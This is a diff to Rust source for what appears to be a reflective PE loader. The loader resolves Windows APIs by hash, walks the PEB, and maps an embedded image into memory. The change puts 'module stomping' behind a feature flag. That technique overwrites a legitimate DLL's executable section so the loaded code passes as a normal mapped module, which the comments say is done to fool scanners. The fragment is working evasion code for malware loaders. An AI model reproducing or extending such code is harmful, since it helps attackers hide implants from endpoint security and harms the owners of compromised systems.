@@ -23,7 +23,9 @@ use crate::api_hash::{
     HASH_VIRTUAL_ALLOC, HASH_VIRTUAL_PROTECT, HASH_LOAD_LIBRARY_A,
     HASH_GET_PROC_ADDRESS, HASH_EXIT_THREAD, HASH_TLS_ALLOC, HASH_TLS_SET_VALUE,
 };
-use crate::peb_walk::{find_kernel32, find_stomp_target};
+use crate::peb_walk::find_kernel32;
+#[cfg(feature = "module_stomp")]
+use crate::peb_walk::find_stomp_target;
 
 // ── Win32 constants ───────────────────────────────────────────────────────────
 const MEM_COMMIT:   u32 = 0x00001000;
@@ -125,24 +127,31 @@ pub unsafe extern "C" fn loader_main(blob_base: *const u8) {
     let first_section     = pe_first_section(pe);
 
     // ── Step 4: Acquire a writable image region ───────────────────────────────
-    // Preferred: stomp a host DLL's RX section — the memory remains MEM_IMAGE
-    // so scanners see it as a normal mapped DLL rather than a private allocation.
-    // Fallback: VirtualAlloc(RW) → map → VirtualProtect per-section to RX/RO/RW.
-    // We never touch RWX — per-section permissions are applied in Step 8.
-    let (stomp_base, stomp_rva) = find_stomp_target(size_of_image, blob_base);
-    let alloc: *mut u8 = if !stomp_base.is_null() {
-        let target = stomp_base.add(stomp_rva as usize) as *mut u8;
-        let mut old_prot: u32 = 0;
-        // Open the RX section for writing; Step 8 will restore correct perms.
-        if (vp)(target, size_of_image, PAGE_READWRITE, &mut old_prot) == 0 {
-            // VirtualProtect failed — fall through to VirtualAlloc
-            va(core::ptr::null_mut(), size_of_image, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE)
+    // Baseline (default): private VirtualAlloc RW → map → VirtualProtect per-section.
+    // module_stomp feature: walk PEB, overwrite a host DLL's RX section so the
+    // mapping appears as MEM_IMAGE.  Falls back to VirtualAlloc if no target found.
+    // Neither path ever produces an RWX region — permissions are set in Step 8.
+    #[cfg(not(feature = "module_stomp"))]
+    let alloc: *mut u8 = va(core::ptr::null_mut(), size_of_image, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+
+    #[cfg(feature = "module_stomp")]
+    let alloc: *mut u8 = {
+        let (stomp_base, stomp_rva) = find_stomp_target(size_of_image, blob_base);
+        if !stomp_base.is_null() {
+            let target = stomp_base.add(stomp_rva as usize) as *mut u8;
+            let mut old_prot: u32 = 0;
+            // Open RX section for writing; Step 8 restores correct permissions.
+            if (vp)(target, size_of_image, PAGE_READWRITE, &mut old_prot) == 0 {
+                // VirtualProtect failed — fall back to private allocation.
+                va(core::ptr::null_mut(), size_of_image, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE)
+            } else {
+                target
+            }
         } else {
-            target
+            va(core::ptr::null_mut(), size_of_image, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE)
         }
-    } else {
-        va(core::ptr::null_mut(), size_of_image, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE)
     };
+
     if alloc.is_null() { return; }
 
     // ── Step 5a: Copy PE headers ──────────────────────────────────────────────
